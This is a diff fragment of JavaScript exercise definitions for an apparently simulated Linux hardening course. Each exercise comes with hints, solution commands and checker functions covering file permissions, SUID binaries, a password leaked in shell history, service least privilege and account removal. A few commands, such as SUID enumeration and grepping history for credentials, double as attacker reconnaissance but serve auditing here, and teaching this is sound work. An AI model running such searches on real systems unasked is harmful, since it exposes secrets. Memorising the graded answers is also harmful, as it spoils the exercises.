+        "The long listing shows permissions as rwx letters for owner, group and everyone else. Look at the last three letters: that's what EVERY user on the server can do.",
+        "`ls -la /srv/bank`",
+        ["ssh deploy@bank-app", "ls -la /srv/bank", "exit"], (w, H) => out(H, /\bls\b.*-\w*l|stat\b/, /-rw-r--r--[^\n]*\.env/, "bank-app"), "s0-perms-procs"),
+      D("s3-env", "Permissions", "Fix it: `.env` should belong to the app's own account `bank`, and nobody else may read it",
+        "Change the owner to bank, then set permissions so only the owner can read and write (600: owner rw, group nothing, others nothing).",
+        "`sudo chown bank:bank /srv/bank/.env`, then `sudo chmod 600 /srv/bank/.env`",
+        ["ssh deploy@bank-app", "sudo chown bank:bank /srv/bank/.env", "sudo chmod 600 /srv/bank/.env", "sudo ls -la /srv/bank", "exit"],
+        w => { const n = FS.get(host(w, "bank-app") || { fs: {} }, "/srv/bank/.env"); return !!n && n.o === "bank" && (n.m & 0o077) === 0; }, "s0-perms-procs"),
+      D("s3-key", "Permissions", "Your private SSH key `~/.ssh/id_ed25519` can be read by every user on the server. Fix it",
+        "A private key must be readable by you alone. SSH itself refuses to use keys that others can read.",
+        "`chmod 600 ~/.ssh/id_ed25519`",
+        ["ssh deploy@bank-app", "chmod 600 ~/.ssh/id_ed25519", "ls -l ~/.ssh", "exit"],
+        w => { const n = FS.get(host(w, "bank-app") || { fs: {} }, "/home/deploy/.ssh/id_ed25519"); return !!n && (n.m & 0o077) === 0; }, "s1-keys"),
+      D("s3-ww", "Permissions", "Find files that ANY user can change (world-writable) under /opt and /srv",
+        "find can search by permission. \"o+w\" means \"others can write\". Limit it to files (-type f).",
+        "`find /opt /srv -type f -perm -o+w`",
+        ["ssh deploy@bank-app", "find /opt -type f -perm -o+w", "exit"], (w, H) => out(H, /find\b.*-perm/, /nightly-report\.sh/, "bank-app"), "s0-perms-procs"),
+      D("s3-script", "Permissions", "root runs `/opt/scripts/nightly-report.sh` every night, and anyone can edit it, so anyone could make root do anything. Fix it",
+        "A script that root runs must be owned by root and writable only by root. 755 means: owner can change it, everyone else can only read and run it.",
+        "`sudo chown root:root /opt/scripts/nightly-report.sh`, then `sudo chmod 755 /opt/scripts/nightly-report.sh`",
+        ["ssh deploy@bank-app", "sudo chown root:root /opt/scripts/nightly-report.sh", "sudo chmod 755 /opt/scripts/nightly-report.sh", "ls -l /opt/scripts", "exit"],
+        w => { const n = FS.get(host(w, "bank-app") || { fs: {} }, "/opt/scripts/nightly-report.sh"); return !!n && n.o === "root" && (n.m & 0o022) === 0; }, "s0-perms-procs"),
+      D("s3-suid", "Permissions", "Some programs always run as root, whoever starts them (the SUID bit). Find them all, and spot the one that isn't a normal system program",
+        "SUID shows as an \"s\" in the permissions and as 4000 in numbers. find can search for it. passwd, sudo, su and mount need it; anything else is suspicious.",
+        "`find / -type f -perm -4000`",
+        ["ssh deploy@bank-app", "sudo find / -type f -perm -4000", "exit"], (w, H) => out(H, /find\b.*-perm\s+[-/]?(4000|u\+s)/, /backup-helper/, "bank-app"), "s0-perms-procs"),
+      D("s3-unsuid", "Permissions", "Remove the SUID bit from `/usr/local/bin/backup-helper`",
+        "chmod can remove one permission without touching the others: \"u-s\" means \"take the s away from the owner\".",
+        "`sudo chmod u-s /usr/local/bin/backup-helper`",
+        ["ssh deploy@bank-app", "sudo chmod u-s /usr/local/bin/backup-helper", "ls -l /usr/local/bin/backup-helper", "exit"],
+        w => { const n = FS.get(host(w, "bank-app") || { fs: {} }, "/usr/local/bin/backup-helper"); return !!n && !(n.m & 0o4000); }, "s0-perms-procs"),
+      D("s3-history", "Secrets", "Someone typed the database password straight into a command. Find it in deploy's shell history",
+        "Bash saves every command you type in ~/.bash_history. Search it for words like pass, postgres or a colon followed by @.",
+        "`grep -n postgres ~/.bash_history`",
+        ["ssh deploy@bank-app", "grep -n postgres ~/.bash_history", "exit"], (w, H) => out(H, /history/, /Purr-Vault/, "bank-app"), "s11-leak"),
+      D("s3-scrub", "Secrets", "Delete that line from the history file. (In real life, also change the password: once written down, treat it as leaked.)",
+        "sed -i can delete every line that matches a pattern, in place.",
+        "`sed -i '/Purr-Vault/d' ~/.bash_history`",
+        ["ssh deploy@bank-app", "sed -i '/Purr-Vault/d' ~/.bash_history", "grep -c Purr ~/.bash_history", "exit"],
+        w => { const t = FS.read(host(w, "bank-app") || { fs: {} }, "/home/deploy/.bash_history"); return t != null && !/Purr-Vault/.test(t); }, "s11-leak"),
+      D("s3-root", "Least privilege", "The bank app runs as root, so a bug in it could take over the whole server. Make it run as the `bank` account instead",
+        "The account a service runs as is the User= line in its unit file. Change it, tell systemd to re-read its files, restart the service, then check which user the process runs as.",
+        "`sudo sed -i 's/^User=root/User=bank/' /etc/systemd/system/bank.service`, `sudo systemctl daemon-reload`, `sudo systemctl restart bank`, `ps aux | grep server.js`",
+        ["ssh deploy@bank-app", "sudo sed -i 's/^User=root/User=bank/' /etc/systemd/system/bank.service", "sudo systemctl daemon-reload", "sudo systemctl restart bank", "ps aux | grep server.js", "exit"],
+        w => { const h = host(w, "bank-app"); return !!h && unitOn(h, "bank") && /^User=bank$/m.test(FS.read(h, "/etc/systemd/system/bank.service") || "") && h.procs.some(p => p.unit === "bank" && p.user === "bank"); }, "s1-systemd"),
+      D("s3-alex", "Accounts", "Alex left the company last month, but their account still exists, with admin rights and an SSH key. Remove Alex's access completely",
+        "Check who has admin rights (the sudo group). Then delete the account and its home folder, which also removes the SSH key inside it.",
+        "`getent group sudo`, then `sudo deluser --remove-home alex`",
+        ["ssh deploy@bank-app", "getent group sudo", "sudo deluser --remove-home alex", "getent group sudo", "exit"],
+        w => { const h = host(w, "bank-app"); return !!h && !h.users.alex && !anyFile(h, "authorized_keys", /alex@old-laptop/); }, "s1-harden")
+    ] });
+}
